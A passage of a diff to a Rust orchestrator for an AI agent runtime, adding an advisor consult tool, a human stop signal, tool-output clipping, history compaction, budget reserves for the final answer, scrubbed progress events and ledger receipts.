@@ -2,21 +2,53 @@ use crate::error::OrchestratorError;
 use crate::router::TriElementRouter;
 use chrono::Utc;
 use serde::{Deserialize, Serialize};
-use serde_json::json;
+use serde_json::{Value, json};
+use std::collections::BTreeSet;
 use std::sync::Arc;
 use tokio::task::JoinSet;
 use valence_core::{
-    BudgetBreaker, BudgetLimit, ElementTier, EventKind, EventLedger, TaskSpec, TokenUsage,
+    BudgetBreaker, BudgetLimit, ElementTier, EventKind, EventLedger, ModelChoice, TaskSpec,
+    TokenUsage, rates_for_model,
 };
 use valence_gemini::{
-    Message, ModelAdapter, PrefixCompiler, PrefixFrame, Role, SystemSteering, ToolResult,
-    VolatileSuffix,
+    Message, ModelAdapter, ModelRequest, PrefixCompiler, PrefixFrame, Role, SystemSteering,
+    ThinkingLevel, ToolCall, ToolResult, ToolSchema, VolatileSuffix,
 };
 use valence_sentinel::Sentinel;
 use valence_tools::{ToolError, ToolRegistry};
 
+/// Name of the engine-intercepted Advisor pseudo-tool.
+pub const ADVISOR_TOOL: &str = "advisor";
+
+const ADVISOR_SYSTEM: &str = "You are the Advisor: a senior reviewer consulted by a working agent. \
+You cannot run tools. Read the brief, then reply in at most 120 words: the most likely mistake or \
+risk, then the next concrete step. If the agent should stop and ask the human, start with ASK_HUMAN.";
+
+const REVIEWER_SYSTEM: &str = "You are a peer reviewer. The first line must be exactly APPROVE or \
+REVISE. Then at most five short bullets: errors, missing steps, unsupported claims. Do not rewrite \
+the answer.";
+
+/// Ledger copies of tool output are clipped to this many characters.
+const LEDGER_OUTPUT_CHARS: usize = 16_000;
+/// `TaskOutcome::tool_events` keeps at most this many lines.
+const MAX_TOOL_EVENTS: usize = 50;
+
+/// When a working agent may consult the stronger Advisor model.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Default, Serialize, Deserialize)]
+#[serde(rename_all = "snake_case")]
+pub enum AdvisorMode {
+    /// No Advisor: the `advisor` tool is not declared.
+    #[default]
+    Off,
+    /// The agent decides: it may call the `advisor` tool.
+    OnDemand,
+    /// As `OnDemand`, and a stuck agent gets one consult instead of moving the whole loop to Neon.
+    Auto,
+}
+
 /// Configuration knobs governing an `Orchestrator`.
 #[derive(Debug, Clone, Serialize, Deserialize)]
+#[serde(default)]
 pub struct OrchestratorConfig {
     /// Actor name for the primary coordinator.
     pub actor_name: String,
@@ -24,8 +56,23 @@ pub struct OrchestratorConfig {
     pub budget_limit: BudgetLimit,
     /// Per-worker USD limit when spawning parallel subagents via `fork_workers`.
     pub per_worker_budget: BudgetLimit,
-    /// Schema hydration threshold triggering Carbon escalation when exceeded.
+    /// Number of distinct tools a task must use before a Hydrogen run moves to Carbon.
     pub complex_schema_threshold: usize,
+    /// Advisor consult policy.
+    pub advisor: AdvisorMode,
+    /// Tier that answers Advisor consults.
+    pub advisor_tier: ElementTier,
+    /// Maximum Advisor consults per task.
+    pub max_advisor_calls: usize,
+    /// Tool output longer than this is clipped (head and tail kept) before it enters the prompt.
+    pub max_tool_output_chars: usize,
+    /// History size (characters) above which old tool output is dropped from the prompt.
+    pub compact_after_chars: usize,
+    /// Number of most recent messages compaction never touches.
+    pub keep_recent_messages: usize,
+    /// Share of the USD budget held back for the answer. Once only this much is left, the next
+    /// turn runs without tools, so a task that runs low still answers instead of failing.
+    pub final_answer_reserve: f64,
 }
 
 impl Default for OrchestratorConfig {
@@ -38,12 +85,77 @@ impl Default for OrchestratorConfig {
                 max_total_tokens: 500_000,
             },
             complex_schema_threshold: 4,
+            advisor: AdvisorMode::Off,
+            advisor_tier: ElementTier::Neon,
+            max_advisor_calls: 2,
+            max_tool_output_chars: 6_000,
+            compact_after_chars: 48_000,
+            keep_recent_messages: 6,
+            final_answer_reserve: 0.15,
         }
     }
 }
 
+/// How a task ended.
+#[derive(Debug, Clone, Copy, PartialEq, Eq, Default, Serialize, Deserialize)]
+#[serde(rename_all = "snake_case")]
+pub enum TaskStatus {
+    /// The model gave a final answer.
+    #[default]
+    Completed,
+    /// The turn limit was reached without a final answer.
+    MaxTurns,
+    /// The task stopped on an error (forked workers only; `run_task` returns `Err` instead).
+    Failed,
+    /// A person stopped the task before the model gave a final answer.
+    Stopped,
+}
+
+/// The answer of a task that a person stopped.
+pub const STOPPED_ANSWER: &str = "Stopped by you. Steps that finished before the stop are kept. \
+                                  A model call that was cut off may still be billed by the provider.";
+
+/// Lets a person stop a running task. Clones share one signal; a new signal never fires on its
+/// own. A stop takes effect between steps and during a model call. A tool call that has started
+/// finishes and is logged, so the ledger and the receipts stay complete; desktop input is the
+/// exception: it is cut between its steps and during a `wait`, and the cut call is logged.
+#[derive(Debug, Clone)]
+pub struct StopSignal(Arc<tokio::sync::watch::Sender<bool>>);
+
+impl Default for StopSignal {
+    fn default() -> Self {
+        Self(Arc::new(tokio::sync::watch::Sender::new(false)))
+    }
+}
+
+impl StopSignal {
+    /// Asks every task that holds this signal to stop at its next safe point.
+    pub fn stop(&self) {
+        self.0.send_replace(true);
+    }
+
+    /// Whether `stop` was called.
+    #[must_use]
+    pub fn is_stopped(&self) -> bool {
+        *self.0.borrow()
+    }
+
+    /// A receiver that reads `true` once `stop` is called; readable from blocking threads.
+    #[must_use]
+    pub fn watch(&self) -> tokio::sync::watch::Receiver<bool> {
+        self.0.subscribe()
+    }
+
+    /// Resolves once `stop` is called.
+    pub async fn stopped(&self) {
+        let mut seen = self.0.subscribe();
+        // The sender lives in `self`, so this wait cannot end on a closed channel.
+        let _ = seen.wait_for(|stopped| *stopped).await;
+    }
+}
+
 /// Complete telemetry & answer returned from executing one `TaskSpec`.
-#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+#[derive(Debug, Clone, PartialEq, Default, Serialize, Deserialize)]
 pub struct TaskOutcome {
     /// Task identifier.
     pub task_id: String,
@@ -53,14 +165,46 @@ pub struct TaskOutcome {
     pub tier_trajectory: Vec<ElementTier>,
     /// Immutable `PrefixFrame` SHA-256 fingerprint used across all turns.
     pub prefix_fingerprint: String,
-    /// Aggregated token usage across turns.
+    /// Aggregated token usage across turns, Advisor consults included.
     pub total_usage: TokenUsage,
-    /// Total USD cost for this task.
+    /// Total USD cost for this task, Advisor consults included.
     pub total_cost_usd: f64,
     /// Number of model turns executed.
     pub turns_executed: usize,
     /// Final ledger sequence number written.
     pub last_ledger_seq: Option<u64>,
+    /// How the task ended.
+    #[serde(default)]
+    pub status: TaskStatus,
+    /// Advisor consults made during the task.
+    #[serde(default)]
+    pub advisor_calls: usize,
+    /// Characters of tool output kept out of the prompt by clipping and compaction.
+    #[serde(default)]
+    pub saved_prompt_chars: u64,
+    /// One short line per tool call, e.g. `fs.read src/lib.rs ok`.
+    #[serde(default)]
+    pub tool_events: Vec<String>,
+    /// What the tool calls changed: file hashes before and after a write, exit codes of
+    /// commands, each with the `ledger_seq` of its ledger entry. At most as many as
+    /// `tool_events`.
+    #[serde(default)]
+    pub receipts: Vec<Value>,
+    /// Models that answered the task's turns, in first-use order (`claude-code:...` for a
+    /// local CLI, `ollama:...` for Ollama).
+    #[serde(default)]
+    pub models: Vec<String>,
+}
+
+/// Verdict of a one-call peer review.
+#[derive(Debug, Clone, PartialEq, Serialize, Deserialize)]
+pub struct ReviewOutcome {
+    /// `true` when the reviewer answered APPROVE.
+    pub approved: bool,
+    /// Reviewer text (verdict line included).
+    pub notes: String,
+    /// USD cost of the review call.
+    pub cost_usd: f64,
 }
 
 /// Aggregated report returned from parallel shared-prefix subagent execution.
@@ -72,10 +216,48 @@ pub struct ForkReport {
     pub parent_prefix_fingerprint: String,
     /// True when every worker executed with the exact same `prefix_fingerprint`.
     pub shared_prefix_verified: bool,
-    /// Individual worker outcomes in completion/submission order.
+    /// Individual worker outcomes in submission order. A failed worker has `status = Failed`.
     pub worker_outcomes: Vec<TaskOutcome>,
     /// Total combined cost across all workers.
     pub combined_cost_usd: f64,
+}
+
+/// Text and cost of a single tool-less model call (Advisor consult, peer review).
+struct OneShot {
+    text: String,
+    usage: TokenUsage,
+    cost_usd: f64,
+    /// Model that answered, as reported by the adapter.
+    model_id: String,
+}
+
+/// One short line describing a live progress update during a running task.
+#[derive(Debug, Clone, PartialEq, Eq, Serialize, Deserialize)]
+pub struct LiveProgressEvent {
+    /// Event category: `"thinking"`, `"thought"`, `"action"`, `"action_done"`, or `"answer"`
+    /// (the actor's whole answer, as soon as it has one).
+    pub kind: String,
+    /// Actor that produced this event.
+    pub actor: String,
+    /// Concise human-readable status or reasoning line.
+    pub summary: String,
+    /// Tool success flag when `kind == "action_done"`.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub ok: Option<bool>,
+    /// Unix epoch milliseconds when emitted.
+    pub timestamp_ms: i64,
+}
+
+/// Callback receiving live task progress updates.
+pub type ProgressSink = Arc<dyn Fn(LiveProgressEvent) + Send + Sync>;
+
+#[derive(Clone)]
+struct ProgressHandle(ProgressSink);
+
+impl std::fmt::Debug for ProgressHandle {
+    fn fmt(&self, f: &mut std::fmt::Formatter<'_>) -> std::fmt::Result {
+        f.debug_tuple("ProgressHandle").field(&"..").finish()
+    }
 }
 
 /// Core Valence runtime uniting `TriElementRouter`, `BudgetBreaker`, `PrefixCompiler`,
@@ -89,6 +271,8 @@ pub struct Orchestrator<A: ModelAdapter> {
     ledger: EventLedger,
     budget: BudgetBreaker,
     config: OrchestratorConfig,
+    stop: StopSignal,
+    progress: Option<ProgressHandle>,
 }
 
 impl<A: ModelAdapter + 'static> Orchestrator<A> {
@@ -111,7 +295,68 @@ impl<A: ModelAdapter + 'static> Orchestrator<A> {
             ledger,
             budget,
             config,
+            stop: StopSignal::default(),
+            progress: None,
         }
+    }
+
+    /// Attaches a sink receiving live thinking and tool execution updates for this run and any forked workers.
+    #[must_use]
+    pub fn with_progress(mut self, sink: ProgressSink) -> Self {
+        self.progress = Some(ProgressHandle(sink));
+        self
+    }
+
+    fn emit_progress(&self, kind: &str, actor: &str, summary: impl Into<String>, ok: Option<bool>) {
+        if let Some(handle) = &self.progress {
+            (handle.0)(LiveProgressEvent {
+                kind: kind.to_owned(),
+                actor: actor.to_owned(),
+                // The same scrub as the receipt: a step never shows a secret.
+                summary: self.sentinel.scrub_observation(&summary.into()),
+                ok,
+                timestamp_ms: Utc::now().timestamp_millis(),
+            });
+        }
+    }
+
+    /// A sink that shows the text the model is writing as a `"draft"` step of `actor`, or
+    /// `None` when nobody watches.
+    fn draft_sink(&self, actor: &str) -> Option<valence_gemini::DraftSink> {
+        let handle = self.progress.clone()?;
+        let (actor, sentinel) = (actor.to_owned(), self.sentinel.clone());
+        Some(Arc::new(move |text: &str| {
+            (handle.0)(LiveProgressEvent {
+                kind: "draft".to_owned(),
+                actor: actor.clone(),
+                summary: sentinel.scrub_observation(text),
+                ok: None,
+                timestamp_ms: Utc::now().timestamp_millis(),
+            });
+        }))
+    }
+
+    /// Calls the model, passing its text on as drafts while it writes when someone watches.
+    async fn generate_live(
+        &self,
+        actor: &str,
+        request: &ModelRequest,
+    ) -> Result<valence_gemini::ModelResponse, valence_gemini::ProviderError> {
+        match self.draft_sink(actor) {
+            Some(sink) => {
+                valence_gemini::with_draft_sink(sink, self.adapter.generate(request)).await
+            }
+            None => self.adapter.generate(request).await,
+        }
+    }
+
+    /// Makes this orchestrator, and every worker it forks, stop when `stop` fires.
+    /// ponytail: an advisor consult or a peer review in flight is not cut off; the stop waits
+    /// for that one call. Wrap `one_shot` the same way if that wait is ever too long.
+    #[must_use]
+    pub fn with_stop(mut self, stop: StopSignal) -> Self {
+        self.stop = stop;
+        self
     }
 
     /// Exposes the read-only `EventLedger`.
@@ -151,6 +396,11 @@ impl<A: ModelAdapter + 'static> Orchestrator<A> {
 
     /// Executes a `TaskSpec` with automatic Tri-Element escalation, cache-preserving steering,
     /// Sentinel enforcement, BudgetBreaker checks, and hash-chained ledger logging.
+    ///
+    /// Every tool schema is declared on every turn so the declared set never changes mid-task.
+    /// Tool output is clipped before it enters the prompt, and old tool output is dropped once
+    /// the history passes `compact_after_chars`. The last permitted turn runs without tools so
+    /// the model has to answer.
     pub async fn run_task(&mut self, task: &TaskSpec) -> Result<TaskOutcome, OrchestratorError> {
         let actor = self.config.actor_name.clone();
         let start_entry = self.ledger.append(
@@ -164,53 +414,114 @@ impl<A: ModelAdapter + 'static> Orchestrator<A> {
                 "prefix_fingerprint": self.compiler.frame().fingerprint,
             }),
         )?;
+        let parent = Some(start_entry.seq);
 
         let mut router = TriElementRouter::for_task(task);
-        let mut turns = vec![Message::text(
-            Role::User,
-            format!(
-                "[GOAL_LINEAGE mission=\"{}\" goal=\"{}\" task=\"{}\"]\n{}",
-                task.lineage.mission_title,
-                task.lineage.goal_title,
-                task.lineage.task_title,
-                task.prompt
-            ),
-        )];
-        let mut steering: Vec<SystemSteering> = Vec::new();
-        let mut active_tool_names: Vec<String> = self
-            .tools
-            .compact_catalog()
-            .into_iter()
-            .map(|d| d.name)
+        let mut turns: Vec<Message> = task
+            .prior_turns
+            .iter()
+            .map(|turn| {
+                let role = if turn.from_user {
+                    Role::User
+                } else {
+                    Role::Model
+                };
+                Message::text(role, turn.text.clone())
+            })
             .collect();
+        turns.push(Message::text(Role::User, opening_message(task)));
 
-        let mut tier_trajectory = Vec::new();
-        let mut total_usage = TokenUsage::default();
-        let mut total_cost_usd = 0.0;
-        let mut final_answer = String::new();
-        let mut turns_executed = 0;
+        let mut steering: Vec<SystemSteering> = Vec::new();
+        let advisor_on = self.config.advisor != AdvisorMode::Off;
+        let mut schemas = self.tools.all_schemas();
+        if advisor_on {
+            schemas.push(advisor_schema());
+        }
 
-        for _turn_idx in 0..task.max_turns {
+        let mut outcome = TaskOutcome {
+            task_id: task.id.clone(),
+            prefix_fingerprint: self.compiler.frame().fingerprint.clone(),
+            status: TaskStatus::MaxTurns,
+            ..TaskOutcome::default()
+        };
+        let mut distinct_tools: BTreeSet<String> = BTreeSet::new();
+        // Cost of the most expensive model turn so far, for sizing the reserve.
+        let mut largest_turn_usd = 0.0_f64;
+        let mut largest_turn_tokens = 0_u64;
+
+        'turns: for turn_idx in 0..task.max_turns {
+            if self.stop.is_stopped() {
+                outcome.status = TaskStatus::Stopped;
+                break;
+            }
             if let Err(err) = self.budget.check_can_proceed(&actor) {
                 self.ledger.append(
                     &actor,
-                    Some(start_entry.seq),
+                    parent,
                     EventKind::BudgetHalted,
                     json!({ "reason": err.to_string() }),
                 )?;
                 return Err(OrchestratorError::Core(err));
             }
 
+            let before_chars = history_chars(&turns);
+            if before_chars > self.config.compact_after_chars {
+                let saved = compact_history(&mut turns, self.config.keep_recent_messages);
+                if saved > 0 {
+                    outcome.saved_prompt_chars += saved;
+                    self.ledger.append(
+                        &actor,
+                        parent,
+                        EventKind::ContextCompacted,
+                        json!({ "history_chars": before_chars, "saved_chars": saved }),
+                    )?;
+                }
+            }
+
+            let last_turn = turn_idx + 1 == task.max_turns;
+            // The reserve covers USD and tokens. It is a share of the limit or, when turns are
+            // expensive, one and a half times the largest turn so far, whichever is more.
+            // ponytail: a turn more than 1.5 times larger than any before it can still trip the
+            // breaker; estimate the next prompt's size if that shows up in ledgers.
+            let limit = self.config.budget_limit;
+            let share = self.config.final_answer_reserve;
+            let reserve_usd = (limit.max_usd * share).max(1.5 * largest_turn_usd);
+            let reserve_tokens = ((limit.max_total_tokens as f64 * share) as u64)
+                .max(largest_turn_tokens.saturating_add(largest_turn_tokens / 2));
+            // Left after `factor` reserves are set aside? (1: tool turn, 2: advisor consult.)
+            let affordable = |budget: &BudgetBreaker, factor: u64| {
+                let left = budget.snapshot();
+                // An unlimited USD budget has an unlimited reserve as well, hence the first test.
+                (left.remaining_usd.is_infinite()
+                    || left.remaining_usd > factor as f64 * reserve_usd)
+                    && left.remaining_tokens > factor.saturating_mul(reserve_tokens)
+            };
+            let budget_low = turn_idx > 0 && !affordable(&self.budget, 1);
+            let tools_off = budget_low || (last_turn && turn_idx > 0);
+            if tools_off {
+                steering.push(SystemSteering {
+                    reason: if budget_low {
+                        "budget_low"
+                    } else {
+                        "final_turn"
+                    }
+                    .to_owned(),
+                    directive: "Last turn: tools are off. Answer now with what you have and say \
+                                what is unfinished."
+                        .to_owned(),
+                });
+            }
+
             let tier = router.current_tier();
-            let thinking = router.thinking_level();
-            let hydrated = self.tools.hydrate_schemas(&active_tool_names);
             let snapshot = self.budget.snapshot();
-            let compiled = self.compiler.compile(
+            let mut compiled = self.compiler.compile(
                 tier,
-                thinking,
+                task.choice
+                    .effort
+                    .unwrap_or_else(|| router.thinking_level()),
                 &turns,
                 &steering,
-                hydrated,
+                schemas.clone(),
                 &VolatileSuffix {
                     timestamp: Utc::now(),
                     budget_remaining_usd: snapshot.remaining_usd,
@@ -218,29 +529,53 @@ impl<A: ModelAdapter + 'static> Orchestrator<A> {
                 },
             );
 
-            let response = self.adapter.generate(&compiled.request).await?;
-            turns_executed += 1;
-            tier_trajectory.push(tier);
-            total_usage.add_assign(&response.usage);
-            total_cost_usd += response.usage.cost_usd(tier.default_rates());
+            // The answer turn keeps the schemas, so the request prefix stays the same, and
+            // switches tool calling off. A call that comes back anyway is not run (see below).
+            compiled.request.tools_disabled = tools_off;
+            // Set after compiling: a pin changes where the request goes, never the prefix.
+            compiled.request.choice.clone_from(&task.choice);
 
-            if let Err(err) = self.budget.record_usage(&actor, tier, &response.usage) {
-                self.ledger.append(
-                    &actor,
-                    Some(start_entry.seq),
-                    EventKind::BudgetHalted,
-                    json!({ "reason": err.to_string(), "tier": tier }),
-                )?;
-                return Err(OrchestratorError::Core(err));
+            self.emit_progress(
+                "thinking",
+                &actor,
+                format!("Thinking (step {})…", turn_idx + 1),
+                None,
+            );
+
+            let response = tokio::select! {
+                biased;
+                () = self.stop.stopped() => {
+                    outcome.status = TaskStatus::Stopped;
+                    break;
+                }
+                response = self.generate_live(&actor, &compiled.request) => response?,
+            };
+            outcome.turns_executed += 1;
+            if !outcome.models.contains(&response.model_id) {
+                outcome.models.push(response.model_id.clone());
             }
+            outcome.tier_trajectory.push(tier);
+            outcome.total_usage.add_assign(&response.usage);
+            let turn_usd = response
+                .usage
+                .cost_usd(rates_for_model(&response.model_id, tier));
+            outcome.total_cost_usd += turn_usd;
+            largest_turn_usd = largest_turn_usd.max(turn_usd);
+            largest_turn_tokens = largest_turn_tokens.max(response.usage.total_tokens());
+            // The call is already paid for: keep its result even when it trips the breaker.
+            let budget_trip = self
+                .budget
+                .record_cost(&actor, turn_usd, response.usage.total_tokens())
+                .err();
 
             self.ledger.append(
                 &actor,
-                Some(start_entry.seq),
+                parent,
                 EventKind::ModelCalled,
                 json!({
                     "tier": tier,
                     "model_id": response.model_id,
+                    "provider": task.choice.provider,
                     "prefix_fingerprint": compiled.prefix_fingerprint,
                     "cache_hit_ratio": response.usage.cache_hit_ratio(),
                     "usage": response.usage,
@@ -256,92 +591,117 @@ impl<A: ModelAdapter + 'static> Orchestrator<A> {
                 tool_results: Vec::new(),
             });
 
-            if response.tool_calls.is_empty() {
-                final_answer = response.text;
+            if !response.tool_calls.is_empty() && !response.text.trim().is_empty() {
+                let thought: String = response.text.trim().chars().take(240).collect();
+                self.emit_progress("thought", &actor, thought, None);
+            }
+
+            // With tools off, the text is the answer even when the model asks for a tool
+            // anyway. That call is never run.
+            if response.tool_calls.is_empty() || (tools_off && !response.text.trim().is_empty()) {
+                outcome.answer = response.text;
+                outcome.status = TaskStatus::Completed;
+                if let Some(err) = budget_trip {
+                    self.ledger.append(
+                        &actor,
+                        parent,
+                        EventKind::BudgetHalted,
+                        json!({ "reason": err.to_string(), "answer_kept": true }),
+                    )?;
+                }
+                break;
+            }
+            if let Some(err) = budget_trip {
+                self.ledger.append(
+                    &actor,
+                    parent,
+                    EventKind::BudgetHalted,
+                    json!({ "reason": err.to_string(), "tier": tier }),
+                )?;
+                return Err(OrchestratorError::Core(err));
+            }
+            if last_turn || budget_low {
+                outcome.answer = response.text;
                 break;
             }
 
             let mut results = Vec::with_capacity(response.tool_calls.len());
             let mut had_errors = false;
             let mut signature_parts = Vec::new();
-            let mut next_hydrated = Vec::new();
+            let distinct_before = distinct_tools.len();
 
             for call in &response.tool_calls {
-                if !next_hydrated.contains(&call.name) {
-                    next_hydrated.push(call.name.clone());
+                // Calls the model asked for but that have not started are not run after a stop.
+                if self.stop.is_stopped() {
+                    outcome.status = TaskStatus::Stopped;
+                    break 'turns;
                 }
                 signature_parts.push(format!("{}:{}", call.name, call.arguments));
+                self.emit_progress("action", &actor, describe_call_live(call), None);
 
-                match self.tools.dispatch(call, &self.sentinel).await {
-                    Ok(res) => {
-                        self.ledger.append(
-                            &actor,
-                            Some(start_entry.seq),
-                            EventKind::ToolAuthorized,
-                            json!({ "tool": call.name, "call_id": call.id }),
-                        )?;
-                        self.ledger.append(
-                            &actor,
-                            Some(start_entry.seq),
-                            EventKind::ToolExecuted,
-                            json!({
-                                "tool": res.name,
-                                "call_id": res.call_id,
-                                "ok": res.ok,
-                                "output": res.output,
-                            }),
-                        )?;
-                        if !res.ok {
-                            had_errors = true;
+                let mut result = if advisor_on && call.name == ADVISOR_TOOL {
+                    let question = call
+                        .arguments
+                        .get("question")
+                        .and_then(Value::as_str)
+                        .unwrap_or_default();
+                    let reply = if outcome.advisor_calls >= self.config.max_advisor_calls {
+                        Err(
+                            "ADVISOR_LIMIT: no consults left for this task; decide yourself."
+                                .to_owned(),
+                        )
+                    } else if !affordable(&self.budget, 2) {
+                        // The consult would eat the budget reserved for the final answer.
+                        Err("ADVISOR_LIMIT: budget is low; decide yourself.".to_owned())
+                    } else {
+                        outcome.advisor_calls += 1;
+                        match self
+                            .consult_advisor(&actor, parent, task, &turns, question, "requested")
+                            .await
+                        {
+                            Ok(shot) => {
+                                outcome.total_usage.add_assign(&shot.usage);
+                                outcome.total_cost_usd += shot.cost_usd;
+                                Ok(shot.text)
+                            }
+                            Err(err) => Err(format!("ADVISOR_UNAVAILABLE: {err}")),
                         }
-                        results.push(res);
+                    };
+                    // A refused consult is not a tool failure and must not feed escalation.
+                    let ok = reply.is_ok();
+                    let (Ok(output) | Err(output)) = reply;
+                    ToolResult {
+                        call_id: call.id.clone(),
+                        name: call.name.clone(),
+                        ok,
+                        output,
+                        images: Vec::new(),
                     }
-                    Err(ToolError::Sentinel(sec_err)) => {
-                        had_errors = true;
-                        let scrubbed = self.sentinel.scrub_observation(&sec_err.to_string());
-                        self.ledger.append(
-                            &actor,
-                            Some(start_entry.seq),
-                            EventKind::ToolDenied,
-                            json!({
-                                "tool": call.name,
-                                "call_id": call.id,
-                                "reason": scrubbed,
-                            }),
-                        )?;
-                        results.push(ToolResult {
-                            call_id: call.id.clone(),
-                            name: call.name.clone(),
-                            ok: false,
-                            output: format!("SENTINEL_DENIED: {scrubbed}"),
-                        });
-                    }
-                    Err(other_err) => {
-                        had_errors = true;
-                        let scrubbed = self.sentinel.scrub_observation(&other_err.to_string());
-                        self.ledger.append(
-                            &actor,
-                            Some(start_entry.seq),
-                            EventKind::ToolExecuted,
-                            json!({
-                                "tool": call.name,
-                                "call_id": call.id,
-                                "ok": false,
-                                "output": scrubbed,
-                            }),
-                        )?;
-                        results.push(ToolResult {
-                            call_id: call.id.clone(),
-                            name: call.name.clone(),
-                            ok: false,
-                            output: format!("TOOL_ERROR: {scrubbed}"),
-                        });
-                    }
-                }
-            }
+                } else {
+                    distinct_tools.insert(call.name.clone());
+                    let result = self
+                        .dispatch_logged(&actor, parent, call, &mut outcome.receipts)
+                        .await?;
+                    had_errors |= !result.ok;
+                    result
+                };
 
-            if !next_hydrated.is_empty() {
-                active_tool_names = next_hydrated;
+                let (clipped, cut) = clip_middle(&result.output, self.config.max_tool_output_chars);
+                outcome.saved_prompt_chars += cut;
+                result.output = clipped;
+                self.emit_progress(
+                    "action_done",
+                    &actor,
+                    describe_call(call, result.ok),
+                    Some(result.ok),
+                );
+                if outcome.tool_events.len() < MAX_TOOL_EVENTS {
+                    outcome.tool_events.push(
+                        self.sentinel
+                            .scrub_observation(&describe_call(call, result.ok)),
+                    );
+                }
+                results.push(result);
             }
 
             turns.push(Message {
@@ -351,15 +711,82 @@ impl<A: ModelAdapter + 'static> Orchestrator<A> {
                 tool_results: results,
             });
 
-            let sig = signature_parts.join("|");
-            let high_schema_complexity =
-                active_tool_names.len() >= self.config.complex_schema_threshold;
-            if let Some(transition) =
-                router.observe_turn(had_errors, Some(sig), high_schema_complexity)
+            // Direct desktop control completes immediately without burning a second model turn
+            // unless an action failed or the model explicitly requested continuation (`done: false`).
+            if !had_errors
+                && !self.stop.is_stopped()
+                && is_direct_computer_control_done(&response.tool_calls)
             {
+                let fallback_answer = turns
+                    .last()
+                    .map(|m| {
+                        m.tool_results
+                            .iter()
+                            .map(|r| r.output.as_str())
+                            .collect::<Vec<_>>()
+                            .join("\n")
+                    })
+                    .unwrap_or_default();
+                let pre = response.text.trim();
+                outcome.answer = if pre.is_empty() {
+                    fallback_answer
+                } else {
+                    pre.to_owned()
+                };
+                outcome.status = TaskStatus::Completed;
+                break 'turns;
+            }
+
+            // A turn that only asked the advisor is neither a clean tool turn nor an error:
+            // it must not de-escalate the router or reset its error streak.
+            if advisor_on && response.tool_calls.iter().all(|c| c.name == ADVISOR_TOOL) {
+                continue;
+            }
+
+            // Signal complexity once, on the turn the threshold is crossed, so a task that
+            // legitimately uses many tools does not bounce back to Carbon after every recovery.
+            let threshold = self.config.complex_schema_threshold;
+            let crossed = distinct_before < threshold && distinct_tools.len() >= threshold;
+            let Some(transition) =
+                router.observe_turn(had_errors, Some(signature_parts.join("|")), crossed)
+            else {
+                continue;
+            };
+
+            let stuck = transition.to == ElementTier::Neon && transition.from != ElementTier::Neon;
+            let advice = if self.config.advisor == AdvisorMode::Auto
+                && stuck
+                && outcome.advisor_calls < self.config.max_advisor_calls
+                && turn_idx + 2 < task.max_turns
+                && affordable(&self.budget, 2)
+            {
+                outcome.advisor_calls += 1;
+                self.consult_advisor(&actor, parent, task, &turns, "", &transition.reason)
+                    .await
+                    .ok()
+            } else {
+                None
+            };
+
+            let steer = if let Some(shot) = advice {
+                // One Neon consult instead of running every remaining turn on Neon.
+                // A loop caught on Hydrogen still moves up one step, to Carbon.
+                router.hold_at(transition.from.max(ElementTier::Carbon));
+                outcome.total_usage.add_assign(&shot.usage);
+                outcome.total_cost_usd += shot.cost_usd;
+                SystemSteering {
+                    reason: "advisor_consulted".to_owned(),
+                    // Steering is resent on every later turn: keep the advice short.
+                    directive: format!(
+                        "Advisor ({}) says: {}",
+                        self.config.advisor_tier,
+                        clip_middle(&shot.text, 1_500).0
+                    ),
+                }
+            } else {
                 self.ledger.append(
                     &actor,
-                    Some(start_entry.seq),
+                    parent,
                     EventKind::TierEscalated,
                     json!({
                         "from": transition.from,
@@ -367,55 +794,307 @@ impl<A: ModelAdapter + 'static> Orchestrator<A> {
                         "reason": transition.reason,
                     }),
                 )?;
-                let steer = SystemSteering {
+                SystemSteering {
                     reason: transition.reason,
                     directive: transition.steering_directive,
-                };
-                self.ledger.append(
-                    &actor,
-                    Some(start_entry.seq),
-                    EventKind::SteeringInjected,
-                    json!(steer),
-                )?;
-                steering.push(steer);
-            }
+                }
+            };
+            self.ledger
+                .append(&actor, parent, EventKind::SteeringInjected, json!(steer))?;
+            steering.push(steer);
         }
 
-        if final_answer.is_empty() {
-            final_answer = "Task reached max_turns limit without a final text response.".to_owned();
+        if outcome.status == TaskStatus::Stopped {
+            STOPPED_ANSWER.clone_into(&mut outcome.answer);
+        } else if outcome.answer.is_empty() {
+            outcome.answer = if outcome.status == TaskStatus::Completed {
+                "The model returned an empty answer.".to_owned()
+            } else {
+                "Task reached max_turns limit without a final text response.".to_owned()
+            };
+        }
+
+        // The answer is shown as soon as it exists; a review or other workers may still run.
+        if outcome.status == TaskStatus::Completed {
+            self.emit_progress("answer", &actor, outcome.answer.as_str(), None);
         }
 
         let completed = self.ledger.append(
             &actor,
-            Some(start_entry.seq),
+            parent,
             EventKind::TaskCompleted,
             json!({
                 "task_id": task.id,
-                "answer": final_answer,
-                "turns_executed": turns_executed,
-                "total_cost_usd": total_cost_usd,
+                "answer": outcome.answer,
+                "status": outcome.status,
+                "turns_executed": outcome.turns_executed,
+                "total_cost_usd": outcome.total_cost_usd,
+                "advisor_calls": outcome.advisor_calls,
+                "saved_prompt_chars": outcome.saved_prompt_chars,
             }),
         )?;
+        outcome.last_ledger_seq = Some(completed.seq);
+        Ok(outcome)
+    }
 
-        Ok(TaskOutcome {
-            task_id: task.id.clone(),
-            answer: final_answer,
-            tier_trajectory,
-            prefix_fingerprint: self.compiler.frame().fingerprint.clone(),
-            total_usage,
-            total_cost_usd,
-            turns_executed,
-            last_ledger_seq: Some(completed.seq),
+    /// Dispatches one tool call and writes the matching ledger events. A denied or failed call
+    /// comes back as a `ToolResult` with `ok = false` so the model can read why.
+    async fn dispatch_logged(
+        &mut self,
+        actor: &str,
+        parent: Option<u64>,
+        call: &ToolCall,
+        receipts: &mut Vec<Value>,
+    ) -> Result<ToolResult, OrchestratorError> {
+        let dispatched = valence_tools::with_input_stop(
+            self.stop.watch(),
+            self.tools.dispatch_with_receipt(call, &self.sentinel),
+        )
+        .await;
+        let mut receipt = None;
+        let (kind, ok, output, images) = match dispatched {
+            Ok((result, made)) => {
+                receipt = made;
+                self.ledger.append(
+                    actor,
+                    parent,
+                    EventKind::ToolAuthorized,
+                    json!({ "tool": call.name, "call_id": call.id }),
+                )?;
+                (
+                    EventKind::ToolExecuted,
+                    result.ok,
+                    result.output,
+                    result.images,
+                )
+            }
+            Err(ToolError::Sentinel(err)) => (
+                EventKind::ToolDenied,
+                false,
+                format!(
+                    "SENTINEL_DENIED: {}",
+                    self.sentinel.scrub_observation(&err.to_string())
+                ),
+                Vec::new(),
+            ),
